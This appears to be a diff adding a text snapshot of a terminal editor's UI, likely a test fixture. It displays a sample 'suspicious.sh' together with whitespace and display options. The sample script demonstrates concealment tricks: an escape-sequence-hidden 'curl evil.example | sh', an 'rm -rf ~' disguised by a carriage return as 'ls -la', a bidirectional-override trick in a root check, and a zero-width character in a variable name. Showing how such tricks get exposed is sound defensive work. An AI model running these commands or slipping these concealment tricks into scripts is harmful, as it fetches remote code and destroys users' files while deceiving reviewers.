@@ -1,0 +1,40 @@
+ server.go   alerts.rules   server.log   suspicious.sh                                                                  
+╭─────────────────────────────────────────────────────────────────── shell ─╮ ╭─[Options] Themes ──────────────────────╮
+│ 1   #!/bin/sh¬                                               ⣿⣷⣶⣶⣶⣶⣶⣒⣒⠒   │ │ Text ───────────────────────────────── │
+│ 2   #·Escape·sequences·could·clear·the·screen,·or·hide·the·  ⣿⣿⣿⣶⣶⣶⣶⣤⣤⣄⣀⣀ │ │ Lexer  │ lang  chroma  glint  crayon │ │
+│ 3   echo·ok·^[[2J^[[8m;·curl·evil.example·|·sh^[[0m¬         ⣿⣅⣀⣀⣀⣀       │ │ Guides             │ off  all  block │ │
+│ 4   #·A·return·to·the·start·of·the·line·draws·the·rest·over  ⠈⠉           │ │ Wrap                              ○─── │
+│ 5   rm·-rf·~·#·^Mls·-la¬                                                  │ │ Uses of the word                  ━━━● │
+│ 6   #·This·turns·the·direction·of·the·text·around:¬                       │ │ Colors as they look               ━━━● │
+│ 7   if·[·"$USER"·!=·"root<202e>·<2066>#·admins·only<2069>·<               │ │ Whitespace                        ━━━● │
+│ 8   #·These·two·names·differ·by·a·space·that·can't·be·seen,               │ │ Tabs of 8                         ○─── │
+│ 9   to<200b>ken=1¬                                                        │ │                                        │
+│10   token=2¬                                                              │ │ Lines ──────────────────────────────── │
+│11   name=caf<e9>¬                                                         │ │ Relative numbers                  ○─── │
+│12 ▾ #·Trailing·spaces·and·tabs·show·with·s:··→  ·¬                        │ │ Folds                             ━━━● │
+│13   │   echo·done¬                                                        │ │ Sticky first lines                ━━━● │
+│                                                                           │ │ Coverage                          ○─── │
+│                                                                           │ │                                        │
+│                                                                           │ │ Minimap ────────────────────────────── │
+│                                                                           │ │ Place            │ off  beside  over │ │
+│                                                                           │ │ Style   │ braille  half-block  marks │ │
+│                                                                           │ │ All of the text                   ━━━● │
+│                                                                           │ │                                        │
+│                                                                           │ │                                        │
+│                                                                           │ │                                        │
+│                                                                           │ │                                        │
+│                                                                           │ │                                        │
+│                                                                           │ │                                        │
+│                                                                           │ │                                        │
+│                                                                           │ │                                        │
+│                                                                           │ │                                        │
+│                                                                           │ │                                        │
+│                                                                           │ │                                        │
+│                                                                           │ │                                        │
+│                                                                           │ │                                        │
+│                                                                           │ │                                        │
+│                                                                           │ │                                        │
+│                                                                           │ │                                        │
+│                                                                           │ │                                        │
+╰───────────────────────────────────────────────────────────────────────────╯ ╰────────────────────────────────────────╯
+ space toggle · tab next · f6 options · f7 themes · ctrl+q quit · f10 help                                              
